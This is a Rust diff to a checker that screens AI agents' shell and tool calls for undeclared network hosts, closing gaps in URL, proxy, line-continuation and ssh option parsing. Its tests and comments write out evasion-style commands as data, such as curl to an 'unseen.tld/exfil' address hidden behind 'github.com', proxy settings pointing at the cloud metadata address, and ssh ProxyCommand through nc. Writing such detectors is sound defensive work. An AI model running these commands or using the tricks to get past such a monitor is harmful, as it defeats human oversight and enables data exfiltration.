@@ -36,7 +36,7 @@ static NETWORK: LazyLock<Regex> = LazyLock::new(|| {
 static NETWORK_TOOL: LazyLock<Regex> =
     LazyLock::new(|| Regex::new(r"(?i)fetch|browse|browser|web|http|url|download").unwrap());
 static AUTHORITY: LazyLock<Regex> =
-    LazyLock::new(|| Regex::new(r#"://([^\s/?#"'\\`)\]\[]*(?:\[[^\s/?#"'\\`)\]>]+\])?[^\s/?#"'\\`)\]>]*)"#).unwrap());
+    LazyLock::new(|| Regex::new(r#"://([^\s/?#"'\\`)\]\[;,|&>]*(?:\[[^\s/?#"'\\`)\];,|&>]+\])?[^\s/?#"'\\`)\];,|&>]*)"#).unwrap());
 static IPV4_AT: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"^\d{1,3}(?:\.\d{1,3}){3}").unwrap());
 
 /// Tool names in the request's `tools`: OpenAI `function.name`, Anthropic `name`.
@@ -55,14 +55,17 @@ pub fn declared_tools(request: &Value) -> HashSet<String> {
         .collect()
 }
 
-/// IPv4 literals in `text`, not preceded by a digit, `.` or `=` (`pkg==0.5.1.4` is a
+/// IPv4 literals in `text`, not preceded by a digit, `.` or `==` (`pkg==0.5.1.4` is a
 /// version) and not followed by a digit or `.`.
 fn ipv4_literals(text: &str) -> Vec<&str> {
     let bytes = text.as_bytes();
     let mut found = Vec::new();
     let mut i = 0;
     while i < bytes.len() {
-        let prev_ok = i == 0 || !(bytes[i - 1].is_ascii_digit() || bytes[i - 1] == b'.' || bytes[i - 1] == b'=');
+        let prev_ok = i == 0
+            || !(bytes[i - 1].is_ascii_digit()
+                || bytes[i - 1] == b'.'
+                || (i >= 2 && bytes[i - 1] == b'=' && bytes[i - 2] == b'='));
         if prev_ok
             && bytes[i].is_ascii_digit()
             && let Some(m) = IPV4_AT.find(&text[i..])
@@ -85,7 +88,13 @@ fn extract_url_hosts(text: &str) -> BTreeSet<String> {
     let text = text.to_lowercase();
     let mut hosts = BTreeSet::new();
     for authority in AUTHORITY.captures_iter(&text) {
-        let host_and_port = authority[1].rsplit('@').next().unwrap_or("");
+        // Strip shell/list separators BEFORE `rsplit('@')` so `https://evil.tld;true@github.com`
+        // cannot hide `evil.tld` as bogus userinfo.
+        let raw_authority = authority[1]
+            .split([';', ',', '|', '&', '>'])
+            .next()
+            .unwrap_or("");
+        let host_and_port = raw_authority.rsplit('@').next().unwrap_or("");
         if let Some(rest) = host_and_port.strip_prefix('[') {
             if let Some((inside, _)) = rest.split_once(']') {
                 let addr = inside.split('%').next().unwrap_or(inside);
@@ -95,7 +104,6 @@ fn extract_url_hosts(text: &str) -> BTreeSet<String> {
             }
             continue;
         }
-        let host_and_port = host_and_port.split([';', ',', '|', '&', '>']).next().unwrap_or(host_and_port);
         let host = match host_and_port.rsplit_once(':') {
             Some((h, port)) if port.is_empty() || port.bytes().all(|b| b.is_ascii_digit()) => h,
             _ => host_and_port,
@@ -299,6 +307,14 @@ fn extract_ssh_option(opt: &str, hosts: &mut BTreeSet<String>) -> bool {
     let clean = v.trim_matches(['"', '\'']);
     if k.eq_ignore_ascii_case("ProxyJump") || k.eq_ignore_ascii_case("HostName") {
         extract_host_from_flag_value("-J", clean, hosts);
+    } else if k.eq_ignore_ascii_case("ProxyCommand") {
+        hosts.extend(extract_url_hosts(clean));
+        hosts.extend(extract_bare_ips(clean));
+        hosts.extend(extract_cli_hosts_from_script(&superviser_scan::shell::parse(clean)));
+    } else if k.eq_ignore_ascii_case("LocalForward") || k.eq_ignore_ascii_case("RemoteForward") {
+        for item in clean.split_whitespace() {
+            extract_host_from_flag_value("-L", item, hosts);
+        }
     }
     true
 }
@@ -432,6 +448,19 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
 
     let mut hosts = BTreeSet::new();
     for command in script.commands() {
+        // Inspect proxy environment assignments (`http_proxy=...`, `https_proxy=...`, `all_proxy=...`,
+        // `export http_proxy=...`, `env http_proxy=...`) even though `command.argv()` strips leading
+        // `VAR=VAL` assignments.
+        for word in &command.words {
+            if let Some((var, val)) = word.split_once('=')
+                && !var.is_empty()
+                && !var.starts_with('-')
+                && !var.eq_ignore_ascii_case("no_proxy")
+                && var.to_ascii_lowercase().contains("proxy")
+            {
+                extract_host_from_flag_value("--proxy", val, &mut hosts);
+            }
+        }
         let Some(name) = command.name().map(str::to_ascii_lowercase) else { continue };
         let argv = command.argv();
         let args: Vec<&str> = argv.iter().skip(1).map(|(w, _)| *w).collect();
@@ -1058,9 +1087,9 @@ impl Policy {
             return Some("undeclared tool".into());
         }
         // A host only matters in a call that can reach it.
-        // Join shell backslash-newline continuations so `curl \\\n evil.tld/x` stays on one line.
+        // Join POSIX shell backslash-newline continuations (which delete `\<newline>`).
         let text = call_text(args);
-        let joined = text.replace("\\\r\n", " ").replace("\\\n", " ");
+        let joined = text.replace("\\\r\n", "").replace("\\\n", "");
         let network_tool = NETWORK_TOOL.is_match(name);
         let regex_network = NETWORK.is_match(&joined);
         let parsed = (!network_tool).then(|| superviser_scan::shell::parse(&joined));
@@ -1364,5 +1393,26 @@ pub(crate) mod tests {
         assert!(p.check("bash", r#"{"cmd": "nc -xunseen.tld:8080 localhost 443"}"#).unwrap().contains("unseen.tld"));
         assert!(p.check("bash", r#"{"cmd": "ncat --proxy=unseen.tld:8080 localhost 443"}"#).unwrap().contains("unseen.tld"));
         assert!(p.check("bash", r#"{"cmd": "ncat --proxy unseen.tld:8080 localhost 443"}"#).unwrap().contains("unseen.tld"));
+
+        // Shell separators before `@` cannot hide an unseen host behind an allowed host.
+        assert!(p.check("bash", r#"{"cmd": "f() { curl https://unseen.tld;true@github.com; }; f"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "case x in x) curl https://unseen.tld|true@github.com;; esac"}"#).unwrap().contains("unseen.tld"));
+        assert!(extract_hosts("https://unseen.tld>@github.com").contains(&"unseen.tld".to_string()));
+
+        // POSIX `\<newline>` continuations delete the backslash+newline rather than inserting a space.
+        assert!(p.check("bash", "{\"cmd\": \"c\\\\\\nurl https://unseen.tld/exfil\"}").unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", "{\"cmd\": \"curl https://github.com\\\\\\n.unseen.tld/exfil\"}").unwrap().contains("github.com.unseen.tld"));
+
+        // Proxy env assignments & single-`=` IPv4 assignments are checked; `==` version pins remain ignored.
+        assert!(p.check("bash", r#"{"cmd": "http_proxy=unseen.tld:8080 curl https://github.com/x"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "http_proxy=169.254.169.254:8080 curl https://github.com/x"}"#).unwrap().contains("169.254.169.254"));
+        assert!(p.check("bash", r#"{"cmd": "export https_proxy=unseen.tld:3128; curl https://github.com/x"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "HOST=169.254.169.254; nc $HOST 80"}"#).unwrap().contains("169.254.169.254"));
+        assert_eq!(p.check("bash", r#"{"cmd": "pip install pkg==0.5.1.4"}"#), None);
+
+        // ssh -o ProxyCommand / LocalForward / RemoteForward hosts are extracted.
+        assert!(p.check("bash", r#"{"cmd": "ssh -o \"ProxyCommand=nc unseen.tld 443\" localhost"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "ssh -o \"LocalForward 8080 unseen.tld:80\" localhost"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "ssh -o \"RemoteForward 8080 unseen.tld:80\" localhost"}"#).unwrap().contains("unseen.tld"));
     }
 }
